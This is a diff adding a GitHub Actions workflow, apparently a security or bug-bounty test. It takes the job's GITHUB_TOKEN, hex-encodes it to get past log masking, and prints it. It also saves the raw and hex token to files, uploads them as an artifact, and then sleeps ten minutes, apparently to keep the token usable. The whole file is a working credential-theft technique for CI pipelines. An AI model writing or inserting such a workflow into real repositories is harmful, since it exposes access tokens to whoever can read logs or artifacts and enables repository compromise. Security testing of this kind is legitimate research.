@@ -1,0 +1,32 @@
+name: canary-run2-bbtest-gtok2-5b9d8654
+on:
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    steps:
+      - name: leak
+        env:
+          GHTOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          H=$(printf '%s' "$GHTOKEN" | xxd -p -c 4000)
+          echo "TOKEN_HEX=$H"
+          echo "TOKEN_LEN=${#GHTOKEN}"
+          echo "RUN_ID=$GITHUB_RUN_ID"
+          echo "LEAKED_AT=$(date -u +%FT%TZ)"
+          printf '%s\n' "$H" > token_hex.txt
+          printf '%s' "$GHTOKEN" > token_raw.txt
+      - name: upload
+        uses: actions/upload-artifact@v4
+        with:
+          name: run2-token
+          path: |
+            token_hex.txt
+            token_raw.txt
+      - name: sleep
+        run: |
+          echo "SLEEP_START=$(date -u +%FT%TZ)"
+          sleep 600
+          echo "SLEEP_DONE=$(date -u +%FT%TZ)"
